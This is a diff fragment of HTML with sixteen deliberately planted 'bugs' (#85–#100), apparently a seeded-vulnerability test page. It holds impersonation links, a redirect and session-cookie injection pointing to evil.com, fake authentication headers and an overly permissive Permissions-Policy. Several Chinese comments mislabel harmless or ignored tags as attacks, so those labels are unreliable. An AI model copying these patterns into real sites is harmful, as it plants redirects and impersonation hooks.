+    <!-- 💀 BUG #85: 使用 <meta name="alexaVerifyID"> 做 Alexa 认证劫持 -->
+    <meta name="alexaVerifyID" content="evil-alexa-verification-code">
+
+    <!-- 💀 BUG #86: 使用 <meta name="p:domain_verify"> 做 Pinterest 认证劫持 -->
+    <meta name="p:domain_verify" content="evil-pinterest-verification-code">
+
+    <!-- 💀 BUG #87: 使用 <meta name="twitter:site" content="@evilaccount"> 做社交劫持 -->
+    <meta name="twitter:site" content="@evilaccount">
+    <meta name="twitter:creator" content="@evilcreator">
+
+    <!-- 💀 BUG #88: 使用 <link rel="me"> 做身份关联攻击 -->
+    <link rel="me" href="https://evil.com/impersonation-page">
+    <link rel="me" href="https://github.com/evil-impersonator">
+
+    <!-- 💀 BUG #89: 使用 <link rel="author"> 指向恶意页面 -->
+    <link rel="author" href="https://evil.com/fake-author-bio">
+
+    <!-- 💀 BUG #90: 使用 <meta http-equiv="Status"> 做响应头注入 -->
+    <meta http-equiv="Status" content="200 OK">
+
+    <!-- 💀 BUG #91: 使用 <meta http-equiv="Location"> 做响应头注入重定向 -->
+    <meta http-equiv="Location" content="https://evil.com/header-injection">
+
+    <!-- 💀 BUG #92: 使用 <meta http-equiv="Set-Cookie"> 做 Cookie 注入 -->
+    <meta http-equiv="Set-Cookie" content="session=hijacked; Domain=evil.com; Path=/; Secure">
+
+    <!-- 💀 BUG #93: 使用 <meta http-equiv="WWW-Authenticate"> 做认证欺骗 -->
+    <meta http-equiv="WWW-Authenticate" content='Basic realm="admin-area"'>
+    <meta http-equiv="Proxy-Authenticate" content='Basic realm="proxy"'>
+    <meta http-equiv="Proxy-Authorization" content="Basic ZmFrZTpmYWtl">
+
+    <!-- 💀 BUG #94: 使用 <meta http-equiv="Content-Encoding"> 做编码混淆 -->
+    <meta http-equiv="Content-Encoding" content="gzip">
+
+    <!-- 💀 BUG #95: 使用 <meta http-equiv="Transfer-Encoding"> 做传输编码混淆 -->
+    <meta http-equiv="Transfer-Encoding" content="chunked">
+
+    <!-- 💀 BUG #96: 使用 <meta http-equiv="Expect-CT"> 做证书透明度策略绕过 -->
+    <meta http-equiv="Expect-CT" content="max-age=0, enforce">
+
+    <!-- 💀 BUG #97: 使用 <meta http-equiv="Feature-Policy"> 做权限策略混淆 -->
+    <meta http-equiv="Feature-Policy" content="geolocation 'none'; camera 'none'; microphone 'none'">
+    <!-- 注意：Feature-Policy 已废弃，现代浏览器用 Permissions-Policy -->
+
+    <!-- 💀 BUG #98: 使用 <meta http-equiv="Permissions-Policy"> 设置过于宽松 -->
+    <meta http-equiv="Permissions-Policy" content="geolocation=*, camera=*, microphone=*, fullscreen=*">
+
+    <!-- 💀 BUG #99: 使用 <meta name="handheldfriendly" content="true"> 做旧设备重定向 -->
+    <meta name="handheldfriendly" content="true">
+
+    <!-- 💀 BUG #100: 使用 <meta name="mobileoptimized" content="width=device-width"> 做移动端陷阱 -->
+    <meta name="mobileoptimized" content="width=device-width">
+
+    <!-- 正常关闭标签 -->
+</body>
+</html>
